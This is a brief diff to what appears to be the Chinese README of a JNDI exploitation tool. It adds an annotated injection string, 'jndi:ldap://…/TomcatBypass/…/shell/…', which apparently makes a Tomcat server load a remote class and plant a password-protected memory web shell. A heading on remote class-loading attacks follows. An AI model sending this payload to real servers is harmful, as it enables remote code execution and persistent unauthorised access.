@@ -1,3 +1,9 @@
+```
+对于 JNDI injection payload 是这一处的说明 ----+ 
+                                              |
+jndi:ldap://127.0.0.1:1389/TomcatBypass <-----+  /M-EX-MS-TSMSFromJMXS/shell/LXB3IDEyMzQ1Ng==
+```
+
 # Basic
 
 引用远程类加载方式打入
